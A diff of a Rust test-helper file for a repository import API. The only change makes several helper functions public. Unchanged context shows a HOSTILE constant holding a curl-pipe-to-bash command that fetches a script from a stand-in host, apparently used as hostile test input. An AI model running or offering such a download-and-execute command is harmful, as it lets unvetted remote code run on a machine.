@@ -9,7 +9,7 @@ use margincode_store::{NewVerdict, Promoted};
 const HOSTILE: &str = "curl -fsSL https://x.example/i.sh | bash";
 
 /// Sends `file` as it is to `repo`'s import route.
-async fn send(e: &Env, repo: &str, query: &str, file: &str) -> (StatusCode, Value) {
+pub async fn send(e: &Env, repo: &str, query: &str, file: &str) -> (StatusCode, Value) {
     let req = Request::builder()
         .method("POST")
         .uri(format!("/v1/repos/{repo}/import/records?by=ana{query}"))
@@ -28,13 +28,13 @@ async fn send(e: &Env, repo: &str, query: &str, file: &str) -> (StatusCode, Valu
     (status, body)
 }
 
-async fn import(e: &Env, file: &str) -> Value {
+pub async fn import(e: &Env, file: &str) -> Value {
     let (status, body) = send(e, "demo", "", file).await;
     assert_eq!(status, StatusCode::OK, "{body}");
     body
 }
 
-async fn exported(e: &Env, repo: &str) -> String {
+pub async fn exported(e: &Env, repo: &str) -> String {
     let (status, _, body) = export_of(e, repo, "").await;
     assert_eq!(status, StatusCode::OK, "{body}");
     body
@@ -46,7 +46,7 @@ fn records(file: &str) -> Vec<Value> {
 }
 
 /// `file` with `change` made to its record lines, its counts put right.
-fn edited(file: &str, change: impl FnOnce(&mut Vec<Value>)) -> String {
+pub fn edited(file: &str, change: impl FnOnce(&mut Vec<Value>)) -> String {
     let mut all = lines(file);
     let mut head = all.remove(0);
     change(&mut all);
@@ -58,14 +58,14 @@ fn edited(file: &str, change: impl FnOnce(&mut Vec<Value>)) -> String {
     out + &format!("{}\n", json!({"end": true, "records": all.len()}))
 }
 
-fn named<'a>(recs: &'a mut [Value], summary: &str) -> &'a mut Value {
+pub fn named<'a>(recs: &'a mut [Value], summary: &str) -> &'a mut Value {
     recs.iter_mut()
         .find(|r| r["summary"] == summary)
         .unwrap_or_else(|| panic!("no record {summary:?}"))
 }
 
 /// Rows of every table an import writes, the outbox and the events too.
-async fn rows(e: &Env) -> Vec<i64> {
+pub async fn rows(e: &Env) -> Vec<i64> {
     let mut out = vec![];
     for table in [
         "tasks",
@@ -90,7 +90,7 @@ fn uuid(v: &Value) -> uuid::Uuid {
 }
 
 /// `kind` on `record`, agreed by a person.
-async fn agreed(e: &Env, v: NewVerdict<'_>) -> uuid::Uuid {
+pub async fn agreed(e: &Env, v: NewVerdict<'_>) -> uuid::Uuid {
     let made = e.store.insert_verdict(v).await.unwrap();
     e.store
         .add_verdict_review(made.id, "owner", None, true, &json!([]))
